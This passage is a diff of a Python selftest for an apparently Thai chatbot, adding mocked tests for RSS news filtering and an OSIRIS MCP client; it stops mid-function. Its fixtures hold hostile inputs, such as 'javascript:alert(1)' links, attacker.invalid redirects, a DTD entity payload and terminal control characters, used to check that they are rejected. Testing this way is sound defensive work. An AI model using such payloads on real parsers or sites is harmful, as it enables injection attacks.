@@ -14,7 +14,10 @@ selftest.py — ทดสอบตัวเองทั้งระบบ (Self-
   7. เรียนรู้จากไฟล์ (markdown, Q&A, =, ย่อหน้า)
   8. Safe Shell: คำสั่งปลอดภัยผ่าน / คำสั่งอันตรายถูกบล็อก
   9. ความจำแชทตัดที่ 20 ข้อความ
- 10. export ข้อความสำรอง + forgot ไม่ลบของอื่น
+ 10. ภาษาอีสาน: บันทึกเฉพาะคำที่เจ้าของสอนและค้นแบบตรงตัว
+ 11. export ข้อความสำรอง + forgot ไม่ลบของอื่น
+ 12. ข่าว RSS: parse/filter/จัดหมวด, ตัดคริปโต, cache, allowlist และคำสั่ง (ไม่ออกเน็ต)
+ 13. OSIRIS MCP: initialize/tools/call, สอง briefs, sanitize, partial failure และ cache 48 ชั่วโมง/retry (mock)
 """
 
 from __future__ import annotations
@@ -22,12 +25,17 @@ from __future__ import annotations
 import os
 import shutil
 import tempfile
+import time
 import traceback
 
 import commands
 import config as C
+import finance_news
 import ingester
+import isan
 import learner
+import maintenance
+import osiris
 import storage
 
 
@@ -55,6 +63,804 @@ def _fresh_db(memory_dir: str) -> dict:
     C.BACKUP_PATH = os.path.join(memory_dir, "knowledge_backup.txt")
     C.ensure_memory_dir()
     return storage.load_all()
+
+
+def _run_finance_news_suite(db: dict, report: Report) -> None:
+    """ทดสอบ RSS ด้วย XML จำลองทั้งหมด — ห้ามออกอินเทอร์เน็ตใน selftest"""
+    import main as main_module
+    from urllib.parse import urlsplit
+    from xml.sax.saxutils import escape
+
+    print()
+    print("[13] ข่าว RSS: แหล่งที่มา/การคัดกรอง/การวิเคราะห์")
+    bp = finance_news.FEEDS[0]
+    sample = b'''<?xml version="1.0" encoding="UTF-8"?>
+    <rss version="2.0"><channel>
+      <item><title>Thailand inflation rises as consumer prices climb</title>
+        <link>https://www.bangkokpost.com/business/economy/test-inflation</link>
+        <description>Inflation report: prices rise &amp; households spend more.</description>
+        <pubDate>Tue, 15 Dec 2026 10:26:00 +0700</pubDate><category>Economy</category>
+      </item>
+      <item><title>Bitcoin price and crypto markets</title>
+        <link>https://www.bangkokpost.com/business/crypto/test-crypto</link>
+        <pubDate>Tue, 15 Dec 2026 10:25:00 +0700</pubDate>
+      </item>
+      <item><title>Business story with a crypto-only path</title>
+        <link>https://www.bangkokpost.com/business/crypto/hidden-crypto</link>
+        <pubDate>Tue, 15 Dec 2026 10:24:30 +0700</pubDate>
+      </item>
+      <item><title>External link should be dropped</title>
+        <link>https://attacker.invalid/news</link>
+        <pubDate>Tue, 15 Dec 2026 10:24:00 +0700</pubDate>
+      </item>
+      <item><title>Non-web link should be dropped</title>
+        <link>javascript:alert(1)</link>
+        <pubDate>Tue, 15 Dec 2026 10:23:00 +0700</pubDate>
+      </item>
+    </channel></rss>'''
+    parsed = finance_news.parse_feed(sample, bp)
+    report.check("RSS: เก็บเฉพาะข่าวที่มีลิงก์ HTTPS ของแหล่งที่อนุญาต", len(parsed) == 1)
+    report.check("RSS: คัดข่าว Bitcoin/crypto ออก", all("crypto" not in item["title"].casefold() for item in parsed))
+    report.check("RSS: คำโปรยเป็นข้อความล้วนและเก็บ & ได้", parsed and parsed[0]["summary"] == "Inflation report: prices rise & households spend more.")
+    report.check("RSS: แปลงวันที่ RSS เป็น UTC พร้อมระบุเขตเวลา", parsed and parsed[0]["published"] == "2026-12-15 03:26 UTC")
+    report.check("RSS: ลิงก์บทความยังชี้ไปยังสำนักข่าวที่ถูกต้อง", parsed and parsed[0]["url"] == "https://www.bangkokpost.com/business/economy/test-inflation")
+    long_link_xml = (
+        "<rss><channel><item><title>Too-long link</title><link>https://www.bangkokpost.com/"
+        + "a" * finance_news.MAX_LINK_CHARS
+        + "</link></item></channel></rss>"
+    ).encode()
+    report.check("RSS: ปฏิเสธลิงก์บทความที่ยาวเกินเพดาน",
+                 finance_news.parse_feed(long_link_xml, bp) == [])
+
+    themes = finance_news.analyze_articles(parsed)
+    report.check("วิเคราะห์: มีหมวดเงินเฟ้อพร้อมหลักฐานคำที่พบ",
+                 themes["articles"][0]["themes"][0]["label"] == "เงินเฟ้อ/ราคา"
+                 and "inflation" in themes["articles"][0]["themes"][0]["evidence"])
+    filtered = finance_news._filter_query(parsed + [{
+        "title": "Central bank rate decision", "summary": "monetary policy update", "categories": []
+    }], "central bank")
+    report.check("คำค้นหลายคำต้องตรงทุกคำ (กรองในเครื่อง)", len(filtered) == 1 and "Central bank" in filtered[0]["title"])
+    report.check("คำค้นไม่ใช้ fuzzy matching", finance_news._filter_query(parsed, "inflaton") == [])
+
+    atom = b'''<feed xmlns="http://www.w3.org/2005/Atom"><entry>
+      <title>European monetary policy statement</title>
+      <link rel="alternate" href="https://www.bangkokpost.com/business/economy/test-atom" />
+      <updated>2026-12-14T08:00:00Z</updated><summary>Central bank rate decision.</summary>
+      <category term="rates" /></entry></feed>'''
+    atom_items = finance_news.parse_feed(atom, bp)
+    report.check("RSS: รองรับรูปแบบ Atom", len(atom_items) == 1 and atom_items[0]["published"] == "2026-12-14 08:00 UTC")
+    guid_permalink = b'''<rss><channel><item><title>Guid link article</title>
+      <guid isPermaLink="true">https://www.bangkokpost.com/business/guid-item</guid>
+      </item></channel></rss>'''
+    guid_non_permalink = b'''<rss><channel><item><title>Guid is not a URL</title>
+      <guid isPermaLink="false">publisher-item-123</guid>
+      </item></channel></rss>'''
+    report.check("RSS: ใช้ RSS guid เป็นลิงก์เมื่อระบุว่าเป็น permalink",
+                 len(finance_news.parse_feed(guid_permalink, bp)) == 1)
+    report.check("RSS: ไม่ใช้ guid ที่ประกาศว่าไม่ใช่ permalink เป็น URL",
+                 finance_news.parse_feed(guid_non_permalink, bp) == [])
+
+    boj = finance_news.FEEDS[-1]
+    boj_xml = (
+        '<rss><channel><item><title>Japan monetary policy</title>'
+        '<link>http://www.boj.or.jp/en/test/policy.htm</link>'
+        '<pubDate>Tue, 15 Dec 2026 10:00:00 +0900</pubDate></item></channel></rss>'
+    ).encode()
+    boj_items = finance_news.parse_feed(boj_xml, boj)
+    report.check("RSS: อัปเกรดลิงก์ HTTP ของ BOJ เป็น HTTPS เฉพาะโดเมนที่อนุญาต",
+                 len(boj_items) == 1 and boj_items[0]["url"] == "https://www.boj.or.jp/en/test/policy.htm")
+    dtd_rejected = True
+    for payload in (
+        b'<!DOCTYPE rss [<!ENTITY x "expansion">]><rss/>',
+        '<!DOCTYPE rss [<!ENTITY x "expansion">]><rss/>'.encode("utf-16"),
+    ):
+        try:
+            finance_news.parse_feed(payload, bp)
+        except finance_news.NewsFetchError:
+            continue
+        dtd_rejected = False
+    report.check("RSS: ปฏิเสธ DTD/entity จาก input ภายนอก (รวม UTF-16)", dtd_rejected)
+    try:
+        finance_news.parse_feed(b" " * (finance_news.MAX_FEED_BYTES + 1), bp)
+        oversized_rejected = False
+    except finance_news.NewsFetchError:
+        oversized_rejected = True
+    report.check("RSS: จำกัดขนาดฟีดก่อน parse", oversized_rejected)
+    report.check("เครือข่าย: URL ฟีดทุกแห่งเป็น HTTPS และ host อยู่ใน allowlist",
+                 all(finance_news._is_allowed_https_url(feed.url, feed.hosts) for feed in finance_news.FEEDS)
+                 and not finance_news._is_allowed_https_url("https://attacker.invalid/rss", bp.hosts)
+                 and not finance_news._is_allowed_https_url("http://www.bangkokpost.com/rss", bp.hosts))
+    safe_text = finance_news._clean_text("News" + chr(27) + "[31m" + chr(0x202E) + " unsafe", 100)
+    report.check("RSS: ลบ ANSI/bidi control จากข้อความที่จะแสดง",
+                 chr(27) not in safe_text and chr(0x202E) not in safe_text)
+    safe_query = finance_news.sanitize_query("Thailand" + chr(27) + " crypto " + chr(0x202E))
+    report.check("คำค้น: ลบ control/bidi ก่อนนำไปแสดงและกรอง", "crypto" in safe_query
+                 and chr(27) not in safe_query and chr(0x202E) not in safe_query)
+
+    def rss_for(feed, title: str, summary: str = "Economic data release") -> bytes:
+        host = urlsplit(feed.url).hostname or ""
+        scheme = "http" if feed.key == "boj_news" else "https"
+        link = f"{scheme}://{host}/test/{feed.key}"
+        return (
+            "<rss><channel><item><title>" + escape(title) + "</title><link>" + escape(link)
+            + "</link><description>" + escape(summary)
+            + "</description><pubDate>Tue, 15 Dec 2026 10:00:00 +0700</pubDate>"
+            + "</item></channel></rss>"
+        ).encode("utf-8")
+
+    requested: list[str] = []
+
+    def fake_fetch(feed):
+        requested.append(feed.url)
+        title = "Thailand monetary policy decision" if feed.key == "bot_news" else "Global economic data release"
+        return rss_for(feed, title)
+
+    result = finance_news.fetch_news("Thailand", fetcher=fake_fetch, now=1_000)
+    report.check("ตัวรวบรวม: เรียกเฉพาะฟีดตายตัวที่อนุญาตครบทุกแหล่ง",
+                 requested == [feed.url for feed in finance_news.FEEDS])
+    report.check("คำค้น: กรองข่าวในเครื่องหลังดึงฟีด", result["matched_count"] == 1
+                 and result["articles"][0]["feed_id"] == "bot_news")
+    report.check("คำค้น: ไม่ถูกต่อท้าย URL ที่ร้องขอ", all("Thailand" not in url for url in requested))
+    report.check("ตัวรวบรวม: ข่าวมี source/date/link ครบ", bool(result["articles"])
+                 and all(item.get("source") and item.get("published") and item.get("url") for item in result["articles"]))
+    report.check("ตัวรวบรวม: ฟีด BOJ ที่อ้างลิงก์ HTTP แสดงเป็น HTTPS",
+                 any(item["feed_id"] == "boj_news" and item["url"].startswith("https://")
+                     for item in finance_news.fetch_news(fetcher=fake_fetch, now=1_001)["articles"]))
+
+    def partial_fetch(feed):
+        if feed.key == "bot_news":
+            raise OSError("offline")
+        return rss_for(feed, "World economic report")
+
+    partial = finance_news.fetch_news(fetcher=partial_fetch, now=1_002)
+    report.check("ตัวรวบรวม: ฟีดเสียหนึ่งแหล่งไม่ทำให้แหล่งอื่นหาย", len(partial["articles"]) == len(finance_news.FEEDS) - 1
+                 and len(partial["issues"]) == 1)
+
+    original_fetch = finance_news._fetch_feed
+    cache_calls: list[str] = []
+
+    def cache_fetch(feed):
+        cache_calls.append(feed.key)
+        return rss_for(feed, "Thailand monetary policy update" if feed.key == "bot_news" else "Global economic data release")
+
+    try:
+        finance_news.clear_cache()
+        finance_news._fetch_feed = cache_fetch
+        first = finance_news.fetch_news("Thailand", now=10_000)
+        calls_after_first = len(cache_calls)
+        second = finance_news.fetch_news("no matching headline", now=10_001)
+        report.check("Cache: query ต่างกันใช้ข้อมูลฟีดในหน่วยความจำเดิม", first["matched_count"] == 1
+                     and second["from_cache"] and len(cache_calls) == calls_after_first == len(finance_news.FEEDS))
+        third = finance_news.fetch_news("Thailand", now=10_000 + finance_news.CACHE_TTL_SECONDS)
+        report.check("Cache: รีเฟรชเมื่อครบอายุ 5 นาที", not third["from_cache"]
+                     and len(cache_calls) == calls_after_first + len(finance_news.FEEDS))
+    finally:
+        finance_news._fetch_feed = original_fetch
+        finance_news.clear_cache()
+
+    # ทดสอบ router ด้วย mock โดยไม่ยิง network และไม่เขียนลงความจำของผู้ใช้
+    original_api = finance_news.fetch_news
+    observed_queries: list[str] = []
+    mock_theme = {"label": "เงินเฟ้อ/ราคา", "evidence": ["CPI"]}
+    mock_result = {
+        "ok": True,
+        "from_cache": False,
+        "fetched_count": 5,
+        "matched_count": 1,
+        "articles": [{
+            "source": "ธนาคารแห่งประเทศไทย · ข่าว",
+            "feed_id": "bot_news",
+            "title": "Thailand CPI rises",
+            "summary": "Consumer prices rose this month.",
+            "published": "2026-12-15 03:00 UTC",
+            "url": "https://www.bot.or.th/th/news/cpi",
+            "themes": [mock_theme],
+        }],
+        "themes": [{"label": "เงินเฟ้อ/ราคา", "count": 1, "watch": "ตรวจตัวเลขชุดเต็ม"}],
+        "issues": [],
+    }
+
+    def fake_api(query=""):
+        observed_queries.append(query)
+        return dict(mock_result)
+
+    try:
+        finance_news.fetch_news = fake_api
+        app = main_module.App(db, osiris_context=None)
+        before_messages = len(db["memory"].get("messages", []))
+        reply, should_exit = app.handle("/ข่าว Thailand")
+        alias_reply, alias_exit = app.handle("/news CPI")
+        help_reply, _ = app.handle("/help")
+        report.check("คำสั่ง: /ข่าว ทำงานผ่าน command router", not should_exit and "Thailand CPI rises" in reply)
+        report.check("คำสั่ง: /news เป็น alias และส่งคำค้นให้ตัวกรอง", not alias_exit and observed_queries == ["Thailand", "CPI"])
+        report.check("คำสั่ง: แสดงแหล่งข่าว วันที่ และลิงก์ต้นทาง", all(value in reply for value in (
+            "แหล่งข่าว:", "วันที่: 2026-12-15 03:00 UTC", "อ่านต่อ: https://www.bot.or.th/th/news/cpi")))
+        report.check("คำสั่ง: แยกข้อมูลที่แหล่งรายงานจากการจัดหมวดอัตโนมัติ",
+                     "รายงานจาก RSS" in reply and "วิเคราะห์อัตโนมัติ" in reply)
+        report.check("คำสั่ง: help แสดงคำสั่งข่าว", "/ข่าว [คำค้น]" in help_reply)
+        report.check("คำสั่ง: ข่าวไม่ถูกบันทึกลง chat memory",
+                     len(db["memory"].get("messages", [])) == before_messages)
+    finally:
+        finance_news.fetch_news = original_api
+
+
+def _run_osiris_suite(db: dict, report: Report, temp_dir: str) -> None:
+    """Test MCP startup, sanitizing, 48-hour cache, refresh retry and isolation."""
+    import json
+    import main as main_module
+    from datetime import datetime, timedelta, timezone
+
+    print()
+    print("[14] OSIRIS world brief: MCP, sanitization, 48-hour cache + retry")
+    cache_dir = os.path.join(temp_dir, "osiris-cache")
+    os.makedirs(cache_dir, exist_ok=True)
+    cache_path = os.path.join(cache_dir, "briefs.json")
+    requests: list[dict] = []
+    global_item = {
+        "kind": "news",
+        "title": "Global update\x1b[31m\u202e",
+        "source": "Wire source",
+        "published": "2026-12-12T00:00:00Z",
+        "place": "World",
+        "excerpt": "A public report.",
+        "url": "https://example.org/global-story",
+        "unexpected": "must not be retained",
+    }
+    thailand_item = {
+        "kind": "quake",
+        "title": "Thailand earthquake",
+        "source": "USGS",
+        "published": "2026-12-12T01:00:00Z",
+        "place": "Thailand",
+        "excerpt": "A sample event.",
+        "url": "javascript:alert(1)",
+    }
+
+    def fake_transport(message: dict, _timeout: float):
+        requests.append(message)
+        if message.get("method") == "initialize":
+            return {
+                "jsonrpc": "2.0",
+                "id": message["id"],
+                "result": {"protocolVersion": osiris.MCP_PROTOCOL_VERSION, "capabilities": {}, "serverInfo": {"name": "osiris"}},
+            }
+        if message.get("method") == "notifications/initialized":
+            return None
+        if message.get("method") == "tools/call":
+            is_thailand = message["params"]["arguments"].get("topic") == "Thailand"
+            item = thailand_item if is_thailand else global_item
+            return {
+                "jsonrpc": "2.0",
+                "id": message["id"],
+                "result": {"structuredContent": {"topic": "Thailand" if is_thailand else None, "items": [item, {"kind": "unknown", "title": "drop me"}]}},
+            }
+        return {"jsonrpc": "2.0", "id": message.get("id"), "error": {"code": -32601, "message": "unexpected"}}
+
+    fixed_now = datetime(2026, 12, 12, 2, 3, 4, tzinfo=timezone.utc)
+    context = osiris.fetch_session_context(transport=fake_transport, now=fixed_now, cache_path=cache_path)
+    methods = [request.get("method") for request in requests]
+    tool_calls = [request for request in requests if request.get("method") == "tools/call"]
+    call_args = {json.dumps(request["params"]["arguments"], sort_keys=True) for request in tool_calls}
+    report.check("MCP: initialize ใช้ protocol ที่รองรับและส่ง initialized notification",
+                 methods[:2] == ["initialize", "notifications/initialized"]
+                 and requests[0]["params"]["protocolVersion"] == "2025-06-18")
+    report.check("MCP: โหลด global + Thailand ด้วย tools/call เพียงสองครั้ง",
+                 len(tool_calls) == 2
+                 and all(request["params"]["name"] == "osiris_world_brief" for request in tool_calls)
+                 and call_args == {json.dumps({"limit": 20}, sort_keys=True),
+                                   json.dumps({"topic": "Thailand", "limit": 20}, sort_keys=True)})
+    class FakeHTTPResponse:
+        status = 200
+        headers = {"Content-Type": "application/json"}
+        final_url = osiris.MCP_URL
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *_args):
+            return False
+
+        def geturl(self):
+            return self.final_url
+
+        def read(self, _limit: int):
+            return b'{"jsonrpc":"2.0","id":44,"result":{}}'
+
+    captured_http: dict = {}
+    original_urlopen = osiris.urlopen
+
+    def fake_urlopen(request, timeout: float):
+        captured_http["url"] = request.full_url
+        captured_http["method"] = request.get_method()
+        captured_http["body"] = json.loads(request.data.decode("utf-8"))
+        captured_http["headers"] = {key.casefold(): value for key, value in request.header_items()}
+        captured_http["timeout"] = timeout
+        return FakeHTTPResponse()
+
+    osiris.urlopen = fake_urlopen
+    try:
+        wire_response = osiris._post_jsonrpc({"jsonrpc": "2.0", "id": 44, "method": "ping", "params": {}}, timeout=4.0)
+    finally:
+        osiris.urlopen = original_urlopen
+    report.check("HTTP: POST ไป MCP URL คงที่พร้อม version/Accept และ timeout",
+                 captured_http.get("url") == osiris.MCP_URL
+                 and captured_http.get("method") == "POST"
+                 and captured_http.get("body", {}).get("method") == "ping"
+                 and captured_http.get("headers", {}).get("mcp-protocol-version") == osiris.MCP_PROTOCOL_VERSION
+                 and "application/json" in captured_http.get("headers", {}).get("accept", "")
+                 and "text/event-stream" in captured_http.get("headers", {}).get("accept", "")
+                 and captured_http.get("timeout") == 4.0
+                 and wire_response.get("id") == 44)
+
+    def redirect_urlopen(_request, timeout: float):
+        response = FakeHTTPResponse()
+        response.final_url = "https://attacker.invalid/api/mcp"
+        return response
+
+    osiris.urlopen = redirect_urlopen
+    try:
+        osiris._post_jsonrpc({"jsonrpc": "2.0", "id": 44, "method": "ping", "params": {}})
+        redirect_rejected = False
+    except osiris.OsirisError as exc:
+        redirect_rejected = exc.code == "redirect_rejected"
+    finally:
+        osiris.urlopen = original_urlopen
+    report.check("HTTP: ปฏิเสธ redirect ออกนอกโดเมน OSIRIS", redirect_rejected)
+
+    report.check("OSIRIS: เก็บเฉพาะ field ที่อนุญาตและลบ ANSI/bidi control",
+                 context["global"]["ok"]
+                 and context["global"]["items"][0]["title"] == "Global update"
+                 and "unexpected" not in context["global"]["items"][0]
+                 and "\x1b" not in context["global"]["items"][0]["title"]
+                 and "\u202e" not in context["global"]["items"][0]["title"])
+    report.check("OSIRIS: อนุญาตลิงก์ HTTPS และปฏิเสธ javascript URL",
+                 context["global"]["items"][0]["url"] == "https://example.org/global-story"
+                 and context["thailand"]["items"][0]["url"] == "")
+    report.check("OSIRIS: snapshot มีเวลา UTC และไม่ขยายเกิน 20 รายการต่อ feed",
+                 context["fetched_at"] == "2026-12-12T02:03:04Z"
+                 and len(context["global"]["items"]) <= osiris.MAX_CONTEXT_ITEMS
+                 and len(context["thailand"]["items"]) <= osiris.MAX_CONTEXT_ITEMS)
+    with open(cache_path, "r", encoding="utf-8") as handle:
+        saved_cache = json.load(handle)
+    report.check("OSIRIS cache: เก็บ brief โลก/ไทยและเวลาแยกจาก session",
+                 saved_cache.get("version") == 1
+                 and saved_cache.get("global", {}).get("fetched_at") == fixed_now.isoformat(timespec="seconds").replace("+00:00", "Z")
+                 and saved_cache.get("thailand", {}).get("fetched_at") == saved_cache.get("global", {}).get("fetched_at"))
+
+    expected_layer_keys = list(osiris.PUBLIC_LAYER_KEYS)
+    sample_layer_url = (
+        "https://osirisai.live/?layers="
+        "transit,cctv_previews,earthquakes,fires,weather,cables,sdk_air,sdk_naval,"
+        "live_clouds,wind,rain,wind_controls,rain_controls,wind_particles"
+    )
+    sample_layer_keys = [
+        "transit", "cctv_previews", "earthquakes", "fires", "weather", "cables",
+        "sdk_air", "sdk_naval", "live_clouds", "wind", "rain", "wind_controls",
+        "rain_controls", "wind_particles",
+    ]
+    selected_keys = osiris.selected_public_layers()
+    report.check("OSIRIS map URL: base URL loads the full registry; explicit share URL keeps its order",
+                 selected_keys == expected_layer_keys
+                 and osiris.selected_public_layers(sample_layer_url) == sample_layer_keys
+                 and osiris.selected_public_layers("https://osirisai.live/?layers=wind,wind,unknown") == ["wind", "unknown"]
+                 and osiris.selected_public_layers("https://osirisai.live/?layers=") == [])
+    report.check("OSIRIS layer map: every current public key has an attributed source and a reader/classification",
+                 set(osiris.PUBLIC_LAYER_LABELS) == set(osiris.PUBLIC_LAYER_SOURCES)
+                 and set(osiris.PUBLIC_LAYER_LABELS) == set(osiris._PUBLIC_LAYER_JOBS) | {
+                     key for key, source in osiris.PUBLIC_LAYER_SOURCES.items() if source.get("mode") in ("visual", "derived")
+                 })
+    try:
+        osiris.selected_public_layers("https://attacker.invalid/?layers=wind")
+        unsafe_map_url_rejected = False
+    except osiris.OsirisError as exc:
+        unsafe_map_url_rejected = exc.code == "invalid_url"
+    too_many_keys = ",".join(f"layer{i}" for i in range(osiris.MAX_SELECTED_LAYERS + 1))
+    try:
+        osiris.selected_public_layers("https://osirisai.live/?layers=" + too_many_keys)
+        oversized_layer_list_rejected = False
+    except osiris.OsirisError as exc:
+        oversized_layer_list_rejected = exc.code == "invalid_url"
+    report.check("OSIRIS map URL: ปฏิเสธ host ที่ไม่ใช่และรายการ layer เกินเพดาน",
+                 unsafe_map_url_rejected and oversized_layer_list_rejected)
+
+    layer_calls: list[str] = []
+
+    def fake_layer_transport(url: str, _timeout: float):
+        from urllib.parse import parse_qs, urlsplit
+
+        layer_calls.append(url)
+        parts = urlsplit(url)
+        query = parse_qs(parts.query)
+        if parts.path == "/api/transit":
+            return {"feeds": [{"id": "bkk", "provider": "Test Transit", "region": "Bangkok", "country": "TH", "vehiclesAtProbe": 14}], "total": 1, "withKey": 0}
+        if parts.path == "/api/earthquakes":
+            return {"earthquakes": [{"id": "q1", "magnitude": 3.2, "place": "Test Ridge", "time": int(fixed_now.timestamp() * 1000), "depth": 7, "lat": 1.5, "lng": 100.2, "url": "https://example.org/quake"}]}
+        if parts.path == "/api/earthquakes/mexico":
+            now_ms = int(fixed_now.timestamp() * 1000)
+            return {"earthquakes": [
+                {"id": "ssn-duplicate", "source": "SSN", "magnitude": 3.4, "place": "Near Test Ridge", "time": now_ms + 5000, "depth": 8, "lat": 1.5, "lng": 100.2},
+                {"id": "ssn-new", "source": "SSN", "magnitude": 2.8, "place": "Test Mexico City", "time": now_ms - 60000, "depth": 12, "lat": 19.43, "lng": -99.13},
+            ]}
+        if parts.path == "/api/fires":
+            return {"fires": [{"title": "Test fire", "lat": 2.0, "lng": 101.0, "confidence": "high", "frp": 3.2}], "source": "NASA-FIRMS (test)"}
+        if parts.path == "/api/weather":
+            return {"events": [{"title": "Test storm", "provider": "Test Provider", "severity": "medium", "area": "Test Coast", "source": "https://example.org/storm"}]}
+        if parts.path == "/data/submarine-cables.json":
+            return {"type": "FeatureCollection", "features": [{"type": "Feature", "properties": {"name": "Test Cable", "length": 123}}]}
+        if parts.path == "/api/flights":
+            return {"commercial_flights": [{"flight": "TEST123", "lat": 13.7, "lng": 100.5, "alt": 9.1, "alt_baro": 30000, "speed_knots": 240}], "private_flights": [{"flight": "N123AB", "lat": 14.0, "lng": 101.0}], "private_jets": [{"flight": "JET123", "lat": 15.0, "lng": 102.0}], "military_flights": [{"flight": "MIL123", "lat": 16.0, "lng": 103.0}], "total": 4, "source": "test-provider", "timestamp": "2026-12-12T02:02:00Z"}
+        if parts.path == "/api/maritime":
+            return {"ships": [{"name": "Test Vessel", "lat": 13.0, "lng": 100.0, "source": "AIS"}], "ports": [{"name": "Test Port"}], "chokepoints": [{"name": "Test Strait"}]}
+        if parts.path == "/api/wind" and "t" not in query:
+            return {"run": "2026-12-12T00:00:00Z", "times": ["2026-12-12T00:00:00Z", "2026-12-12T03:00:00Z"]}
+        if parts.path == "/api/wind" and "t" in query:
+            return {"refTime": "2026-12-12T00:00:00Z", "ni": 3, "nj": 1, "u": [30, 40, 50], "v": [40, 30, 0]}
+        if parts.path == "/api/rain":
+            base_ms = int(fixed_now.timestamp() * 1000)
+            return {"host": "https://tile.rainviewer.com", "frames": [{"time": base_ms - 600000, "path": "/v2/radar/test-old"}, {"time": base_ms, "path": "/v2/radar/test-new"}]}
+        if parts.path == "/api/satellites":
+            sats = [
+                {"name": "Test Comms Sat", "lat": 1.0, "lng": 2.0, "alt": 550, "mission": "Commercial Comms", "category": "comms", "noradId": "00001"},
+                {"name": "Test Military Sat", "lat": 3.0, "lng": 4.0, "alt": 700, "mission": "Military Recon", "category": "military", "noradId": "00002"},
+                {"name": "Test Nav Sat", "lat": 5.0, "lng": 6.0, "alt": 20000, "mission": "Navigation", "category": "navigation", "noradId": "00003"},
+                {"name": "Test Earth Sat", "lat": 7.0, "lng": 8.0, "alt": 800, "mission": "Earth Observation", "category": "earth_obs", "noradId": "00004"},
+                {"name": "Test Science Sat", "lat": 9.0, "lng": 10.0, "alt": 500, "mission": "Space Station", "category": "science", "noradId": "00005"},
+            ]
+            return {"satellites": sats, "total": 5, "category_counts": {"comms": 1, "military": 1, "navigation": 1, "earth_obs": 1, "science": 1, "other": 0}, "source": "test-tle", "timestamp": "2026-12-12T02:02:00Z"}
+        if parts.path == "/api/cctv":
+            return {"cameras": [{"id": "cam1", "name": "Test Camera", "city": "Bangkok", "country": "TH", "source": "TestCCTV", "lat": 13.75, "lng": 100.5, "url": "https://media.example.org/watch"}], "total": 1, "sources": {"TestCCTV": 1}, "pendingRegions": []}
+        if parts.path == "/api/live-news":
+            return {"feeds": [{"id": "feed1", "name": "Test News Live", "city": "Bangkok", "country": "TH", "url": "https://example.org/live", "embed_allowed": True, "category": "news", "language": "en"}], "total": 1}
+        if parts.path == "/api/news":
+            return {"news": [
+                {"title": "Test located alert", "source": "t.me/TestFeed", "source_name": "Test Feed", "published": "2026-12-12T02:00:00Z", "link": "https://example.org/alert", "place": {"name": "Test City", "label": "Test City, Country"}, "coords": [13.75, 100.5], "location_precision": "city"},
+                {"title": "Alert without a resolved place", "place": None},
+            ], "total": 2, "sources": [{"handle": "TestFeed"}], "timestamp": "2026-12-12T02:00:00Z"}
+        if parts.path == "/api/infrastructure":
+            return {"infrastructure": [{"id": "nuc1", "name": "Test Nuclear Site", "city": "Bangkok area", "country": "TH", "status": "Operational", "reactors": 1, "capacityMW": 500, "owner": "Test operator", "sourceUrl": "https://example.org/site"}], "total": 1}
+        if parts.path == "/api/gdelt":
+            return {"events": [{"id": "gdacs1", "name": "Test GDACS Alert", "type": "flood", "alert": "orange", "severity": "medium", "country": "TH", "lat": 13.5, "lng": 100.5, "url": "https://example.org/gdacs"}], "total": 1, "source": "GDACS RSS API"}
+        if parts.path == "/api/gdelt-events":
+            return {"events": [{"id": "g1", "name": "Test GDELT event", "country": "TH", "lat": 13.5, "lng": 100.5, "quad_label": "Verbal Conflict", "goldstein": -2.5, "articles": 3, "url": "https://example.org/gdelt", "date": "2026-12-12T02:00:00Z"}], "total": 1, "window": "test-window"}
+        if parts.path == "/api/malware":
+            return {"threats": [{"ip": "203.0.113.8", "family": "TestBot", "lat": 20.0, "lng": 100.0, "status": "online", "first_seen": "2026-12-12T01:00:00Z", "source": "Test malware feed"}], "total": 1, "online": 1, "source": "Test malware source", "last_poll": "2026-12-12T02:00:00Z"}
+        if parts.path == "/api/cyber-attacks":
+            return {"indicators": [{"ip": "203.0.113.9", "family": "TestC2", "lat": 21.0, "lng": 101.0, "status": "online", "first_seen": "2026-12-12T01:30:00Z", "source": "Feodo Tracker"}], "total": 1, "online": 1, "source": "Feodo Tracker + TweetFeed", "fetched_at": "2026-12-12T02:00:00Z"}
+        if parts.path == "/api/cloudflare-radar" and query.get("probe") == ["1"]:
+            return {"configured": False, "source": "Cloudflare Radar"}
+        raise AssertionError(f"unexpected OSIRIS route: {parts.path}")
+
+    layer_snapshot = osiris.fetch_selected_layers(
+        transport=fake_layer_transport, now=fixed_now, sleep_fn=lambda _delay: None,
+    )
+    layer_by_key = {entry["key"]: entry for entry in layer_snapshot.get("results", [])}
+    report.check("OSIRIS layers: every registered key handled without an SSE or media request",
+                 layer_snapshot.get("selected") == expected_layer_keys
+                 and len(layer_by_key) == len(expected_layer_keys)
+                 and layer_snapshot.get("data_count") == 28
+                 and layer_snapshot.get("visual_count") == 8
+                 and layer_snapshot.get("derived_count") == 1
+                 and layer_snapshot.get("gated_count") == 2
+                 and layer_snapshot.get("error_count") == 0
+                 and all(entry.get("state") in ("loaded", "partial", "visual_only", "derived_only", "gated") for entry in layer_by_key.values())
+                 and len(layer_calls) == 21
+                 and all("/api/sdk/stream" not in url and "media.example.org" not in url for url in layer_calls)
+                 and all(url.startswith("https://osirisai.live/") for url in layer_calls))
+    report.check("OSIRIS layers: viewport/parent dependencies, categories and model/radar semantics stated",
+                 layer_by_key["transit"]["state"] == "partial"
+                 and "bbox" in layer_by_key["transit"]["note"]
+                 and layer_by_key["cctv"]["state"] == "loaded"
+                 and "not opened or decoded" in layer_by_key["cctv"]["note"]
+                 and layer_by_key["cctv_previews"]["state"] == "visual_only"
+                 and "Camera metadata may be present" in layer_by_key["cctv_previews"]["note"]
+                 and layer_by_key["sat_comms"]["count"] == 1
+                 and layer_by_key["sat_military"]["count"] == 1
+                 and layer_by_key["wind"]["state"] == "loaded"
+                 and "mean 5.0 m/s" in layer_by_key["wind"]["summary"]
+                 and layer_by_key["rain"]["count"] == 2
+                 and layer_by_key["sdk_sea"]["state"] == "derived_only"
+                 and layer_by_key["cf_outages"]["state"] == "gated"
+                 and layer_by_key["global_incidents"]["source"].find("GDACS") >= 0)
+    report.check("OSIRIS layers: earthquakes merge USGS/Mexico SSN and deduplicate by time/place; pins derive from /api/news",
+                 layer_by_key["earthquakes"]["state"] == "loaded"
+                 and layer_by_key["earthquakes"]["count"] == 2
+                 and "SSN (UNAM)" in layer_by_key["earthquakes"]["source"]
+                 and any(item["source"] == "SSN (UNAM)" for item in layer_by_key["earthquakes"]["items"])
+                 and layer_by_key["alert_pins"]["count"] == 1
+                 and "keyword-based location" in layer_by_key["alert_pins"]["note"]
+                 and any(item["title"] == "Test located alert" for item in layer_by_key["alert_pins"]["items"]))
+
+    def no_preview_network(_url: str, _timeout: float):
